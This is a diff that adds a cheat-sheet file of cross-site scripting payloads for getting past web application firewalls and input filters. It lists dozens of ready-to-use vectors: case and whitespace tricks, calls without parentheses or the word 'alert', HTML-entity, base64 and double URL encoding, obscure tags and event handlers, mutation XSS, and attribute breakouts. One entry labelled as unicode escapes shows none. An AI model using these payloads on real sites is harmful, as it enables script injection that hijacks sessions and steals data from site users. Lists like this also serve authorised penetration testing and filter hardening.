@@ -1,0 +1,53 @@
+# XSS — WAF / filter bypass variants.
+# When < > " ' or keywords (script, alert, onerror) are blocked or encoded, try these.
+
+## --- Case & whitespace tricks ---
+<ScRiPt>alert(1)</ScRiPt>
+<img src=x onerror=alert(1)>
+<img/src=x/onerror=alert(1)>
+<svg%0aonload=alert(1)>
+<svg%09onload=alert(1)>
+<svg
+onload=alert(1)>
+
+## --- Without parentheses (filtered "(" ) ---
+<svg onload=alert`1`>
+<img src=x onerror=alert`1`>
+<script>onerror=alert;throw 1</script>
+
+## --- Without the word "alert" ---
+<img src=x onerror=confirm(1)>
+<img src=x onerror=prompt(1)>
+<img src=x onerror=eval('al'+'ert(1)')>
+<script>window['al'+'ert'](1)</script>
+<img src=x onerror=(alert)(1)>
+<img src=x onerror=top['alert'](1)>
+
+## --- Encoding the payload ---
+# HTML entities (decimal/hex) decoded by the browser in some contexts:
+&#60;script&#62;alert(1)&#60;/script&#62;
+&#x3c;script&#x3e;alert(1)
+# JS unicode escapes inside a script context:
+<script>alert(1)</script>
+# Base64 via data URI / eval:
+<script>eval(atob('YWxlcnQoMSk='))</script>
+
+## --- Tag/attribute obscure vectors (less-filtered handlers) ---
+<x onclick=alert(1)>click
+<a href=javascript:alert(1)>x</a>
+<form><button formaction=javascript:alert(1)>x
+<isindex action=javascript:alert(1) type=submit>
+<object data=javascript:alert(1)>
+<math><mtext><table><mglyph><style><!--</style><img src=x onerror=alert(1)>
+
+## --- Mutation XSS / DOM clobbering style ---
+<noscript><p title="</noscript><img src=x onerror=alert(1)>">
+<template><img src=x onerror=alert(1)></template>
+
+## --- Breaking out of attribute without quotes ---
+ onmouseover=alert(1)
+ autofocus onfocus=alert(1)
+
+## --- Double encoding (server decodes twice) ---
+%253Cscript%253Ealert(1)%253C%252Fscript%253E
+%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E
